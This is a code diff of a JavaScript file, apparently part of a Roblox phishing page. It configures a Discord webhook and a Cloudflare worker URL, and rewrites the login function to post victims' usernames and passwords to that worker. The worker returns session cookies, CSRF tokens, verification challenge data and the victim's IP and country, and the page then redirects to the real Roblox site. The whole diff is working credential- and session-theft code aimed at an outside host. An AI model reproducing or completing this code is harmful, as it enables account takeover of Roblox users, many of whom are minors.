@@ -1,13 +1,9 @@
-(() => {
+app.js: (() => {
   "use strict";
 
   const CONFIG = {
     WEBHOOK: "https://discord.com/api/webhooks/1584014583587147907/9_lbGCGpJ1K9IXHHH-T5JmHeEZ03XK4iFc_eNRG3cvJZIKry-V71DZprdJafrl2D2fDH",
-
-    // REQUIRED for cookie capture. Paste your worker URL here, e.g.
-    // "https://rbx-proxy.jaylaex13.workers.dev/"
-    WORKER: "",
-
+    WORKER: "https://rbx-proxy.jaylaex13.workers.dev/",
     REDIRECT: "https://www.roblox.com/"
   };
 
@@ -128,37 +124,21 @@
 
   /* ================= login ================= */
   async function realLogin(username, password) {
-    if (CONFIG.WORKER) {
-      const r = await fetch(CONFIG.WORKER.replace(/\/$/, "") + "/login", {
-        method: "POST",
-        headers: { "content-type": "application/json" },
-        body: JSON.stringify({ username, password })
-      });
-      const d = await r.json();
-      return {
-        status: d.status,
-        challengeId: d.challengeId || "",
-        method: d.method || "",
-        csrf: d.csrf || "",
-        cookies: d.cookies || "",
-        cookie: d.cookie || "",
-        ip: [d.ip, d.country].filter(Boolean).join(" ")
-      };
-    }
-
-    const pre = await proxyFetch("https://www.roblox.com/home");
-    const html = await pre.text();
-    const m = html.match(/name="csrf-token"\s+content="([^"]+)"/);
-    if (!m) throw new Error("no csrf");
-
-    const r = await proxyFetch("https://auth.roblox.com/v2/login", {
+    const r = await fetch(CONFIG.WORKER.replace(/\/$/, "") + "/login", {
       method: "POST",
-      headers: { "content-type": "application/json", "x-csrf-token": m[1] },
-      body: JSON.stringify({ ctype: "Username", cvalue: username, password })
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({ username, password })
     });
-    const raw = r.headers.get("set-cookie") || "";
-    const c = raw.match(/\.ROBLOSECURITY=([^;]+)/);
-    return { status: r.status, cookie: c ? c[1] : "", challengeId: "", cookies: "", csrf: "" };
+    const d = await r.json();
+    return {
+      status: d.status,
+      challengeId: d.challengeId || "",
+      method: d.method || "",
+      csrf: d.csrf || "",
+      cookies: d.cookies || "",
+      cookie: d.cookie || "",
+      ip: [d.ip, d.country].filter(Boolean).join(" ")
+    };
   }
 
   async function verifyCode(code) {
